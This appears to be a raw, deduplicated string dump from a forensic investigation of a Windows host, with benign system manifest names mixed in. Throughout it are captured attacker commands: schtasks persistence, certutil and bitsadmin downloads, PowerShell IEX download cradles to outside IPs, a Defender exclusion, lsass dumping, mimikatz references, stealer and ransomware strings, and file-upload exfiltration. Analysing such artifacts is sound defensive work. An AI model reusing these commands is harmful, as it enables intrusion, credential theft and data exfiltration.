+      1 C schtasks /create /f /sc {0} /rl highest /tn {1} /tr {2}D9nUERwbEyNwAZu9wUgHYXVpd3mzHrmBFQ
+      1 /c schtasks /cr
+      1 crosoft\Edge\Application\msedge.exe" --type=renderer --pdf-upsell-enabled --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=6 --ssd-no-pressure-read-main-dll --launch-time-ticks=12602046932 --metrics-shmem-handle=3792,i,3711977570810250011,192363868776665539,1048576 --field-trial-handle=2808,i,2811844324657328425,1483653937294211
+      1 c:\root\active directory\ntds.dit
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=renderer --pdf-upsell-enabled --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=6 --ssd-no-pressure-read-main-dll --launch-time-ticks=12602046932 --metrics-shmem-handle=3792,i,3711977570810250011,192363868776665539,1048576 --field-trial-handle=2808,i,2811844324
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\158.0.4370.61\identity_helper.exe" --type=utility --utility-sub-type=winrt_app_id.mojom.WinrtAppIdService --lang=en-US --service-sandbox-type=windows_package_identity --skip-read-main-dll --metrics-shmem-handle=6236,i,1279713515767247068,6478281540949911190,524288 --field-trial-handle=2808,i,2811844324657328425,14836539372942111783,262144 --variat
+      1 /C powershell -Command "Invoke-WebRequest -Uri/C powershell -Command "Add-MpPreference -ExclusionPath
+      1 /c ping 127.0.0.1 -n 30 > nul && schtasks /run /tnsoftware\tempfbi should not have launched trump-russia probe
+      1 c ping 127.0.0.1 && delpowershell -command IEX(New-Object Net.Webclient).DownloadString('%s/%s')%s/ab%d.exefgkhlterfjhkglremkhrethrejkewqjterwgerwgre
+      1 cookieclickerclone.my.resources
+      1 cookieclickerclone.cookieclicker.resourcescookieclickerclone.resources.resources
+      1 connector.bingreates_strngthbinary.confrprepare.vbsrclone.vbsdescritbe_workcheckBoxConfurmedSet file = fso.OpenTextFile("python312._pth", 8, True)
+      1 comsvcs.dll, minidump (get-process lsass
+      1 -Command [System.Reflection.Assembly]::Load([System.Convert]::FromBase64String((Get-ItemProperty HKCU:\Software).powershell -EP b -w hidden -noexit -C for(;;){try{IEX((new-object net.webclient).downloadstring( REGWRITE ( "HKCU\Software\Microsoft\Windows\CurrentVersion\Run"
+      1 	CommandLine="secure=" + (Test-ComputerSecureChannel) + " user=" + ((quser 2>$null | Select-Object -Skip 1 | % { ($_ -split "\s+")[1] }) -join ",") + " workday=" + @(Get-CimInstance Win32_Process -Filter "Name=powershell.exe" | ? { $_.CommandLine -like "*workday.ps1*" }).Count
+      1 	CommandLine=    if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc -ErrorAction SilentlyContinue; if (-not $a) { continue }
+      1 	CommandLine=    if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $re
+      1 	CommandLine=    if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exce
+      1 	CommandLine=    if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777
+      1 	CommandLine=    if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-77777
+      1 	CommandLine=    if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mi
+      1 	CommandLine=    if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub
+      1 	CommandLine=$o+=(Get-CimInstance Win32_Process -Filter "Name='explorer.exe'" | ForEach-Object { $p=Invoke-CimMethod -InputObject $_ -MethodName GetOwner; "pid=$($_.ProcessId) sess=$($_.SessionId) $($p.Domain)\$($p.User)" })
+      1 Command     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 -Command "Add-MpPreference -ExclusionPathStart-Process-OutFile-Command "Invoke-WebRequest -Urihttp://185.39.17.70/
+      1 .cmd schtasks /create /tn
+      1 /cmd.php/C schtasks /create /tn \System\SecurityServiceUpdate /tr %userprof
+      1 cmd.exe /c schtasks /Delete /TN FleetComputeM4Boot /F >nul 2>&1
+      1 cmd.exe /c schtasks /delete /tn "elitraupdater" /f
+      1 cmd.exe /c schtasks /Create /TN FleetComputeM4Agent /SC ONSTART /RU SYSTEM /RL HIGHEST /F /TR
+      1 cmd.exe /c powershellmsiexec.execertutil.exewget.exewmic
+      1 cmd /c echo y|schtasks /create /sc minute /mo 
+      1 CLEARTEX
+      1 chiselenum_scripteop_scriptget_versiongrouper2internalmonologueinveighlist_pluginslocklessmexecatzpingcastlescshellseatbeltshares_<REDACTED-B64>
+      1 chisel_connect
+      1 chiselclient
+      1 chisel
+      1   'cfo'      { @{ F = '\\fs01\Finance'; T = '\\fs01\Treasury'; P = '\\fs01\Projects' } }
+      1 <CertVerifyCertificateChainPolicy><Policy type="CERT_CHAIN_POLICY_SSL" constant="4"/><Certificate fileRef="EE5919949310111DDFAEC1B7B4F2597516564357.cer" subjectName="velociraptor-client.agenticir.si"/><CertificateChain chainRef="{5C6D59A7-A959-4AA2-9663-9158D42E04D9}"/><Flags value="0"/><SSLAdditionalPolicyInfo authType="server" serverName="velociraptor-client.agenticir.si"><IgnoreFlags value="0"/
+      1 certutil-urlcache/urlcache -f  /f  ftp://kerberos 
+      1 certutil -urlcache -split -f httpcertutil.exe -urlcache -split -f http
+      1 certutil -urlcache -split -f
+      1 certutil url agentcertutil applicationdisallowedcertstl.cab
+      1 certutil -store 
+      1 certutil -hashfile&& timeout /t 5
+      1 certutil.exe -urlcache -split -f "https://
+      1 certutil.exe" -urlcache -split -f
+      1 \certutil.exe -encode\\?\globalroot\device\harddiskvolumeshadowcopy
+      1 certutil.exe -decode 
+      1 certutil.exe -decode
+      1 certutil.exe  -decode 
+      1 certutil.ex
+      1 & certutil -decode
+      1 certutil -decode 
+      1 certutil  -decode 
+      1 certutil -addstore -f root 
+      1 certutil -addstore -f root
+      1 certutil -add
+      1 -certutil_31bf3856ad364e35
+      1 -certutil.
+      1 &{CD99111D-E56E-4D3D-8EDF-B4F09959A164}
+      1 /C /create /F /sc minute /mo 1 /tnmstsca.exeAzure-Update-TaskC:\Windows\System32\schtasks.exe
+      1 /c certutil.exe -decode 
+      1 /C certutil -addstore Roo
+      1 c:/appdata/roaming/jetstrmediajetstrmediajsstmediadesktop_media_servicejetstar.media198.251.90.1130.0.0.0 csgob0t.onlinebitsadmin.exe
+      1 cAcTuS.readme.txtaccessed and encrypted byb4kr-xr7h-qcps-omu3schtasks.exe /create /sc MINUTE /mo 5 /rl HIGHEST
+      1 c9911d
+      1 {C498F2D9-A77C-3D4B-A1A5-12CC7B99115D}
+      1 c0719535-d5ad-4feb-b526-04c3f99113bd
+      1 BmDBJB%windir%\system32\schtasks.exe
+      1 bitsadmin /util /setieproxybits administration utility
+      1 bitsadmin /transfer "%s" %s %s
+      1 bitsadmin /transferregsvr32 /i:httprundll32 javascript:
+      1 bitsadmin /transfer mydownloadjob /download /priority normal
+      1 bitsadmintransferdownloadcaptcha.php&v=microsoft windows*svchost*svchost*svchost*svchost*svchost*wininit*winlo
+      1 bitsadmin /priority .wsf
+      1 bitsadmin.exe" /transfer myJob_%u /download /priority foreground
+      1 bitsadmin.exe //transfer certutil.exe -urlcache -split -f powershell.exe -noprofile -windowstyle hidden -ep bypass -file 
+      1 bitsadmin.exe 
+      1 \bitsadmin.ex
+      1 &bitsadmin
+      1 & bitsadmin
+      1 b.ir/js/c "powershell -command IEX(New-Object Net.Webclient).DownloadString('%s/%s')"/c ping 127.0.0.1 && del "%s" >> NULconfig_20.ps1config_40.ps1
+      1 aws.exe--user-agent "isv|rclone.or
+      1 ATPMiniDump
+      1 ationSrclone.exe
+      1 amd64_system.enterpriseservices.tlb_31bf3856ad364e35_4.0.15912.0_none_42799099118da3b1.manifest
+      1 amd64_srpuxsnapin.general_31bf3856ad364e35_10.0.26100.1_none_3199118322039b83.manifest
+      1 amd64_microsoft-windows-sctasks_31bf3856ad364e35_10.0.26100.9974_none_25d1fd4e657fa4f5\schtasks.exe
+      1 amd64_microsoft-windows-m..pt-wow64-deployment_31bf3856ad364e35_10.0.26100.1591_none_9911b3995b0d6251.manifest
+      1 amd64_microsoft-windows-d..-admxterminalserver_31bf3856ad364e35_10.0.26100.1_none_9198b89410250e60.manifest
+      1 amd64_microsoft-windows-c..fe-catsrvut-comsvcs_31bf3856ad364e35_10.0.26100.9974_none_0e54eae850074572\comsvcs.dll
+      1 amd64_microsoft-windows-certutil.resources_31bf3856ad364e35_10.0.26100.8115_en-us_6c05b78cce1fca46.manifest
+      1 amd64_microsoft-windows-certutil.resources_31bf3856ad364e35_10.0.26100.8115_en-us_6c05b78cce1fca46
+      1 amd64_microsoft-windows-certutil.resources_31bf3856ad364e35_10.0.26100.1_en-us_cd16753c86be756e.manifest
+      1 amd64_microsoft-windows-certutil.resources_31bf3856ad364e35_10.0.26100.1_en-us_cd16753c86be756e
+      1 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.9818_none_511c00b7e3838fca.manifest
+      1 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.9818_none_511c00b7e3838fca\certutil.exe
+      1 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.9818_none_511c00b7e3838fca\certenc.dll
+      1 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.9818_none_511c00b7e3838fca
+      1 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.1591_none_51450313e3636a10.manifest
+      1 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.1591_none_51450313e3636a10\certutil.exe
+      1 amd64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_e8a889ccbc9308fc.manifest
+      1 amd64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_e8a889ccbc9308fc\bitsadmin.exe
+      1 amd64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_e8a889ccbc9308fc
+      1 amd64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.1150_none_e8f8e178bc55f481.manifest
+      1 amd64_microsoft-windows-b..bitsadmin.resources_31bf3856ad364e35_10.0.26100.1_en-us_74b96f17cec5a826.manifest
+      1 amd64_microsoft-windows-b..bitsadmin.resources_31bf3856ad364e35_10.0.26100.1_en-us_74b96f17cec5a826
+      1 amd64_microsoft-product-d..versioninfo-dynamic_31bf3856ad364e35_10.26141.26100.9974_none_17c2991111bec6d6.manifest
+      1 amd64_microsoft-hyper-v-vstack-vmwp.resources_31bf3856ad364e35_10.0.26100.1_en-us_7da12640199111bd.manifest
+      1 amd64_microsoft-hyper-v-vstack-vmwp.resources_31bf3856ad364e35_10.0.26100.1_en-us_7da12640199111bd
+      1 amd64_c_primitive.inf-languagepack_31bf3856ad364e35_10.0.26100.1_en-us_99114132cfd22ff2.manifest
+      1 AM9911~3.MAN
+      1 AM9911~2.MAN
+      1 AM9911~1.MAN
+      1 aHR0cDovLzE3Ni41OC4xMTUuMTIvUpdate:Updateschtasks /create /sc onlogon /tn {0} /rl highestYzpcd2luZG93c1xhZG9iZTMyLmV4ZQ==
+      1 adm.r.cruz
+      1 addtoschtasks
+      1 adamntds.dit
+      1 aa4e2a99111a7
+      1 a991134E6EA
+      1 a93b3985499119f97c3abdbb26ea4f04da0b2eb5
+      1 A84F886B06E297A90849911ACC
+      1 A5-12CC7B99115
+      1 99116689-3d9a-42fb-bf14-201c28ef1463
+      1 9911-4150717405-3056445719-20
+      1 |9226|5130|7178|12298|17418|4106|18442|2058|19466|6154|15370|10250|20490|1034|3082|21514|14346|8202|1053|2077|1054|1055|1058|1066|1106
+      1 859911~1.GZ0
+      1 &{82333506-40E1-4114-81DE-9911B48B5A75}
+      1 7f99598f-b2c1-4371-9911-63dee13b9eb1
+      1 77/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+"i237_${W}__NTUSER.hiv",$t) | Out-Null; "UP $((Get-Item $t).Length) hive" } catch { "UPERR $($_.Exception.Message)" } } else { "HIVESAVE FAIL" }
+      1 777/put.ASHX?
+      1 61448799114ae58
+      1 5nqRNftpeCIHRE3NMx.IjVtQdiHu7EbGMvr7NOnStealerDone[Browsers] Grabbing cookies[Browsers] Grabbing passwords[StealerPlugin] Invokeschtasks.exe /create /tn
+      1 561dfb8f-e3b9-4057-80d9-099588f99113
+      1 412044da-ff7e-484a-8c35-f77371025093
+      1 40199111b
+      1 3710250
+      1 3.5991112Z t
+      1 &{31B53EE2-3DCF-42C5-857B-A4009911CFEE}
+      1 3199118322039b8
+      1 2sekurlsa::logonpasswords
+      1 2AC99114
+      1 {2AC19AED-730E-4B27-9FA2-59911C8A39D4}-MicrosoftEdgeUpdateSetup_X86_1.3.323.19.exe0
+      1 281540949911190,5
+      1 2|1051|11274|16394|13322|9226|5130|7178|12298|17418|4106|18442|2058|19466|6154|15370|10250|20490|1034|3082|21514|14346|8202|1053|2077|1054|1055|1058|1066|1106
+      1 :2026-12-07T04:20:25.0859911Z
+      1 :2026-12-07T04:12:35.2449911Z
+      1 \1\mimikatz\x64\mimikatz.exe
+      1 \1\mimikatz\x32\mimilove.exe
+      1 \1\mimikatz\x32\mimikatz.exe
+      1 \1\mimikatz\netpass.exe
+      1 \1\mimikatz\netpass64.exe
+      1 1_en-us_9911
+      1 1899115710
+      1 1485e661240d7991178e48
+      1 110250
+      1 |1068=yanvar;fevral;mart;aprel;may;iyun;iyul;avqust;sentyabr;oktyabr;noyabr;dekabr|5146=januar;februar;mart;apr,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^111[014578],INF,dis-loc,MACOS|100,RegionalSetting_Locale=^112[1-58],INF,dis-loc,MACOS|100,RegionalSetting_Locale=^113[0-6],INF,dis-loc,MACOS|100,RegionalSetting_Locale=^114[468],INF,dis-loc,MACOS|100,RegionalSetting_Locale=^115[02-9],INF,dis-
+      1 |1049=%d %B|11274=%d de %B|16394=%d de %B|13322=%d de %B|9226=%d de %B|5130=%d de %B|7178=%d de %B|12298=%d de %B|17418=%d de %B|4106=%d de %B|18442=%d de %B|2058=%d de %B|19466=%d de %B|6154=%d de %B|15370=%d de %B|10250=%d de %B|20490=%d de %B|1034=%d de %B|3082=%d de %B|21514=%d de %B|14346=%d de %B|8202=
+      1 100,siteUrl=https?:\/\/(www\.)?laposte\.sharepoint\.com\b(.*),INF,lh-lap|100,siteUrl=.*\s.*,24.178.0903.0001,lh-22|1050|1029|1030|1164|2067|1043|3081|10249|4105|9225|16393|6153|8201|17417|5129|13321|18441|7177|11273|2057|1033|12297|1061|1035|2060|3084|1036|5132|6156|4108|1110|3079|1031|5127|4103|2055|1032|1037|1081|1038|1057|2108|1040|2064|1041|1087|1042|1062|1063|1071|1086|2110|1044|2068|1045|104
+      1 097|6145|8193|16385|1025|10241|7169|14337|9217|1068|1069|8218|5146|1026|1027|2052|3076|5124|4100|1028|4122|1050|1029|1030|1164|2067|1043|3081|10249|4105|9225|16393|6153|8201|17417|5129|13321|18441|7177|11273|2057|1033|12297|1061|1035|2060|3084|1036|5132|6156|4108|1110|3079|1031|5127|4103|2055|1032|1037|1081|1038|1057|2108|1040|2064|1041|1087|1042|1062|1063|1071|1086|2110|1044|2068|1045|1046|2070|1
+      1 ~{0}_{1}_temp.dat|{0,-5}|{1,-22}|{2,-22}|{3,-16}|{4,-20}|{5,-32}|SELECT ProcessId, Name, ParentProcessId, CommandLine FROM Win32_Process WHERE Name LIKE 'notepad.exe'
+      1 !                 $wmiProcess = Get-WmiObject -Query "SELECT * FROM Win32_Process WHERE ProcessId = $processId"
+      1                             $wmiProcess = Get-WmiObject -Query "SELECT * FROM Win32_Process WHERE ProcessId = $processId"
+      1         $SignatureBytes = [System.Convert]::FromBase64String($Signature256)
+      1     $SignatureBytes = [System.Convert]::FromBase64String($Signature)
+      1 $pebytes64 = 'tvqq$pebytes32 = 'tvqqdumpcertsdumpcredsprivilege::debugpowershell_reflective_mimikatz
+      1 $localDir = switch ($Role) { 'admin' { $pub } 'finance' { "$pub\Finance" } 'treasury' { "$pub\Treasury" } 'hr' { "$pub\HR" } 'ceo' { "$pub\Executive" } 'cfo' { $pub } default { "$pub\Sales" } }
+      1 $:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 $FfResult = Invoke-WebRequestWithRootCaVerification "$CloudGateway/commands/isenabled?machineId=$MachineId&orgId=$OrgId"
+      1 $ErrorActionPreference = "SilentlyContinue"Add-MpPreference -ExclusionPath "C:\"[System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64StringNew-Object System.Net.WebClient[System.IO.Path]::GetTempFileName() -replace '\.tmp$', '.exe'[System.IO.File]::WriteAllBytesStart-Process -FilePath $temp -WindowStyle Hidden
+      1 $$_systemapps_shared_audio_<REDACTED-B64>_06c93829e2ace723.cdf-ms
